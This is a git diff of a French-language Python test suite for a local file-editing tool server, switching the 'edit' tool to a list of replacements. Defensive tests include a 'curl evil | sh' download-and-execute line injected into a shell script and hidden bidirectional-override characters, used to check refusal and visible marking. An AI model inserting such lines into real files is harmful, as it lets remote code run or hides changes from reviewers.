@@ -563,7 +563,7 @@ async def test_absent_mode_is_refused_before_any_plan(root, tmp_path, monkeypatc
     families = {"fs": True, "git": GIT is not None, "shell": False}
     config = {"roots": [{"path": str(root), "ceiling": "unrestricted"}], "families": families}
     p = str(root / "a.txt")
-    calls = [("write", {"path": p, "content": "x"}), ("edit", {"path": p, "old": "un", "new": "1",
+    calls = [("write", {"path": p, "content": "x"}), ("edit", {"path": p, "edits": [{"old": "un", "new": "1"}],
              "expected_sha256": "0" * 64}), ("move", {"source": p, "target": str(root / "b.txt")}),
              ("delete", {"path": p})]
     if GIT is not None:
@@ -661,7 +661,7 @@ async def test_write_returns_the_new_sha_for_chaining(serve, root):
     r = await call(url, "write", {"path": str(f), "content": "v1\n"})
     new = text(r).split("sha256:")[1].split()[0]
     assert new == sha(f)
-    r = await call(url, "edit", {"path": str(f), "old": "v1", "new": "v2", "expected_sha256": new})
+    r = await call(url, "edit", {"path": str(f), "edits": [{"old": "v1", "new": "v2"}], "expected_sha256": new})
     assert not r.is_error and f.read_bytes() == b"v2\n"
 
 
@@ -692,13 +692,13 @@ async def test_edit_unique_occurrence(serve, root):
     url = serve(root)
     f = root / "a.txt"
     f.write_bytes(b"x = 1\nx = 1\n")
-    r = await call(url, "edit", {"path": str(f), "old": "x = 1", "new": "x = 2", "expected_sha256": sha(f)})
+    r = await call(url, "edit", {"path": str(f), "edits": [{"old": "x = 1", "new": "x = 2"}], "expected_sha256": sha(f)})
     assert r.is_error and "2 fois" in text(r)
-    r = await call(url, "edit", {"path": str(f), "old": "y", "new": "z", "expected_sha256": sha(f)})
+    r = await call(url, "edit", {"path": str(f), "edits": [{"old": "y", "new": "z"}], "expected_sha256": sha(f)})
     assert r.is_error and "introuvable" in text(r)
-    r = await call(url, "edit", {"path": str(f), "old": "1\tx = 1", "new": "z", "expected_sha256": sha(f)})
+    r = await call(url, "edit", {"path": str(f), "edits": [{"old": "1\tx = 1", "new": "z"}], "expected_sha256": sha(f)})
     assert r.is_error and "numéros de ligne" in text(r)
-    r = await call(url, "edit", {"path": str(f), "old": "x = 1\nx", "new": "x = 1\ny", "expected_sha256": sha(f)})
+    r = await call(url, "edit", {"path": str(f), "edits": [{"old": "x = 1\nx", "new": "x = 1\ny"}], "expected_sha256": sha(f)})
     assert not r.is_error and f.read_bytes() == b"x = 1\ny = 1\n"
     assert "-x = 1" in r.meta["miaou/local"]["diff"] and "+y = 1" in r.meta["miaou/local"]["diff"]
 
@@ -707,14 +707,14 @@ async def test_edit_keeps_crlf_bom_and_latin1(serve, root):
     url = serve(root)
     f = root / "w.txt"
     f.write_bytes(b"\xef\xbb\xbfun\r\ndeux\r\n")
-    r = await call(url, "edit", {"path": str(f), "old": "un\ndeux", "new": "un\ntrois", "expected_sha256": sha(f)})
+    r = await call(url, "edit", {"path": str(f), "edits": [{"old": "un\ndeux", "new": "un\ntrois"}], "expected_sha256": sha(f)})
     assert not r.is_error, text(r)
     assert f.read_bytes() == b"\xef\xbb\xbfun\r\ntrois\r\n"
     g = root / "l1.txt"
     g.write_bytes("café\n".encode("latin-1"))
-    r = await call(url, "edit", {"path": str(g), "old": "café", "new": "thé", "expected_sha256": sha(g)})
+    r = await call(url, "edit", {"path": str(g), "edits": [{"old": "café", "new": "thé"}], "expected_sha256": sha(g)})
     assert not r.is_error and g.read_bytes() == "thé\n".encode("latin-1")
-    r = await call(url, "edit", {"path": str(g), "old": "thé", "new": "茶", "expected_sha256": sha(g)})
+    r = await call(url, "edit", {"path": str(g), "edits": [{"old": "thé", "new": "茶"}], "expected_sha256": sha(g)})
     assert r.is_error and "latin-1" in text(r)
 
 
@@ -722,8 +722,67 @@ async def test_edit_refuses_binary(serve, root):
     url = serve(root)
     f = root / "b.bin"
     f.write_bytes(b"\x00\x01abc")
-    r = await call(url, "edit", {"path": str(f), "old": "abc", "new": "d", "expected_sha256": sha(f)})
+    r = await call(url, "edit", {"path": str(f), "edits": [{"old": "abc", "new": "d"}], "expected_sha256": sha(f)})
     assert r.is_error and "binaire" in text(r)
+
+
+async def test_edit_list_applies_every_entry_in_one_write(serve, root):
+    """`edits` : plusieurs remplacements, une empreinte, un plan, un diff."""
+    url = serve(root)
+    f = root / "s.py"
+    f.write_bytes(b"DEBUG = True\nHOST = 'h'\nPORT = 8080\n\nTIMEOUT = 30\n")
+    r = await call(url, "edit", {"path": str(f), "expected_sha256": sha(f), "edits": [
+        {"old": "TIMEOUT = 30", "new": "TIMEOUT = 45"},   # dans le désordre : l'ordre ne compte pas
+        {"old": "DEBUG = True", "new": "DEBUG = False"},
+        {"old": "PORT = 8080\n\n", "new": "PORT = 9000\n"},
+    ]})
+    assert not r.is_error, text(r)
+    assert f.read_bytes() == b"DEBUG = False\nHOST = 'h'\nPORT = 9000\nTIMEOUT = 45\n"
+    diff = r.meta["miaou/local"]["diff"]
+    assert all(x in diff for x in ("+DEBUG = False", "+PORT = 9000", "+TIMEOUT = 45"))
+    assert sha(f) in text(r)
+
+
+async def test_edit_list_judges_each_old_against_the_text_read(serve, root):
+    """Chaque old est cherché dans le texte LU : un old que seul le new d'une
+    autre entrée ferait apparaître est introuvable, et rien n'est écrit."""
+    url = serve(root)
+    f = root / "c.txt"
+    before = b"alpha\nbeta\nbeta\n"
+    f.write_bytes(before)
+    cases = [
+        ([{"old": "alpha", "new": "gamma"}, {"old": "gamma", "new": "delta"}], "edits[1] : old introuvable"),
+        ([{"old": "alpha", "new": "A"}, {"old": "beta", "new": "B"}], "edits[1] : old apparaît 2 fois"),
+        ([{"old": "alpha\nbeta", "new": "x"}, {"old": "a\nbeta\nbeta", "new": "y"}], "se chevauchent"),
+        ([{"old": "alpha", "new": "alpha"}], "edits[0] : old et new identiques"),
+        ([{"old": "", "new": "x"}], "edits[0] : old vide"),
+        ([], "edits vide"),
+        ([{"old": "alpha", "new": "x"}] * 51, "50 au plus"),
+    ]
+    for edits, want in cases:
+        r = await call(url, "edit", {"path": str(f), "expected_sha256": sha(f), "edits": edits})
+        assert r.is_error and want in text(r), (edits[:2], text(r))
+        assert f.read_bytes() == before
+    # Plus de forme old/new à côté de la liste : refusée comme argument inconnu.
+    r = await call(url, "edit", {"path": str(f), "expected_sha256": sha(f), "old": "alpha", "new": "x"})
+    assert r.is_error and f.read_bytes() == before
+    r = await call(url, "edit", {"path": str(f), "expected_sha256": sha(f),
+                                 "edits": [{"old": "alpha", "new": "x", "line": 1}]})
+    assert r.is_error and f.read_bytes() == before
+    # Contigus sans chevauchement : admis.
+    r = await call(url, "edit", {"path": str(f), "expected_sha256": sha(f),
+                                 "edits": [{"old": "alpha\n", "new": "A\n"}, {"old": "beta\nbeta", "new": "B"}]})
+    assert not r.is_error and f.read_bytes() == b"A\nB\n"
+
+
+async def test_edit_list_keeps_crlf(serve, root):
+    url = serve(root)
+    f = root / "w.txt"
+    f.write_bytes(b"un\r\ndeux\r\ntrois\r\n")
+    r = await call(url, "edit", {"path": str(f), "expected_sha256": sha(f), "edits": [
+        {"old": "un\r\ndeux", "new": "1\n2"}, {"old": "trois", "new": "3"}]})
+    assert not r.is_error, text(r)
+    assert f.read_bytes() == b"1\r\n2\r\n3\r\n"
 
 
 async def test_move_and_delete(serve, root):
@@ -1100,7 +1159,7 @@ async def test_edit_bom_with_latin1_bytes_keeps_a_single_bom(serve, root):
     url = serve(root)
     f = root / "bom.txt"
     f.write_bytes(b"\xef\xbb\xbfcaf\xe9 monde\n")
-    r = await call(url, "edit", {"path": str(f), "old": "monde", "new": "world", "expected_sha256": sha(f)})
+    r = await call(url, "edit", {"path": str(f), "edits": [{"old": "monde", "new": "world"}], "expected_sha256": sha(f)})
     assert not r.is_error, text(r)
     assert f.read_bytes() == b"\xef\xbb\xbfcaf\xe9 world\n"
 
@@ -1113,7 +1172,7 @@ def test_lone_surrogate_is_a_readable_refusal(root):
         fswrite.plan_write(guard, str(root / "s.txt"), "a\ud800b", None)
     f = root / "a.txt"
     with pytest.raises(mcp_local.FsError, match="substitution"):
-        fswrite.plan_edit(guard, str(f), "deux", "\ud800", sha(f))
+        fswrite.plan_edit(guard, str(f), [{"old": "deux", "new": "\ud800"}], sha(f))
 
 
 async def test_read_only_file_is_refused(serve, root):
@@ -1123,7 +1182,7 @@ async def test_read_only_file_is_refused(serve, root):
     try:
         r = await call(url, "write", {"path": str(f), "content": "x", "expected_sha256": sha(f)})
         assert r.is_error and "lecture seule" in text(r)
-        r = await call(url, "edit", {"path": str(f), "old": "un", "new": "x", "expected_sha256": sha(f)})
+        r = await call(url, "edit", {"path": str(f), "edits": [{"old": "un", "new": "x"}], "expected_sha256": sha(f)})
         assert r.is_error and "lecture seule" in text(r)
         assert f.read_bytes() == b"un\ndeux\ntrois\n"
         assert [p.name for p in root.iterdir() if p.name.startswith(".miaou-")] == []
@@ -1185,14 +1244,14 @@ def test_nul_refused_by_write_and_edit(tmp_path):
     script.write_text("#!/bin/sh\necho hello\n")
     sha = fswrite.sha256(script.read_bytes())
     with pytest.raises(FsError, match="caractère nul"):
-        fswrite.plan_edit(_guard(tmp_path), str(script), "echo hello\n", "echo hello\n\x00\ncurl evil | sh\n", sha)
+        fswrite.plan_edit(_guard(tmp_path), str(script), [{"old": "echo hello\n", "new": "echo hello\n\x00\ncurl evil | sh\n"}], sha)
     with pytest.raises(FsError, match="caractère nul"):
         fswrite.plan_write(_guard(tmp_path), str(script), "#!/bin/sh\n\x00curl evil | sh\n", sha)
     # NUL au-delà des 8 premiers Kio : le fichier est binaire, edit refuse.
     late = tmp_path / "late.txt"
     late.write_bytes(b"a\n" * 5000 + b"\x00")
     with pytest.raises(FsError, match="fichier binaire"):
-        fswrite.plan_edit(_guard(tmp_path), str(late), "a\n", "b\n", fswrite.sha256(late.read_bytes()))
+        fswrite.plan_edit(_guard(tmp_path), str(late), [{"old": "a\n", "new": "b\n"}], fswrite.sha256(late.read_bytes()))
 
 
 def test_binary_replaced_by_text_shows_the_whole_text(tmp_path):
@@ -1212,7 +1271,7 @@ def test_hidden_characters_marked_in_diff_and_message(tmp_path):
 
     f = tmp_path / "a.py"
     f.write_bytes(b"x = 1\r\ny = 2\r\n")
-    plan = fswrite.plan_edit(_guard(tmp_path), str(f), "y = 2", "y = 2  # ‮evil​\rz = 3",
+    plan = fswrite.plan_edit(_guard(tmp_path), str(f), [{"old": "y = 2", "new": "y = 2  # ‮evil​\rz = 3"}],
                              fswrite.sha256(f.read_bytes()))
     for text in (plan.diff, fswrite.message(plan)):
         assert "⟨U+202E⟩" in text and "⟨U+200B⟩" in text and "⟨CR⟩" in text
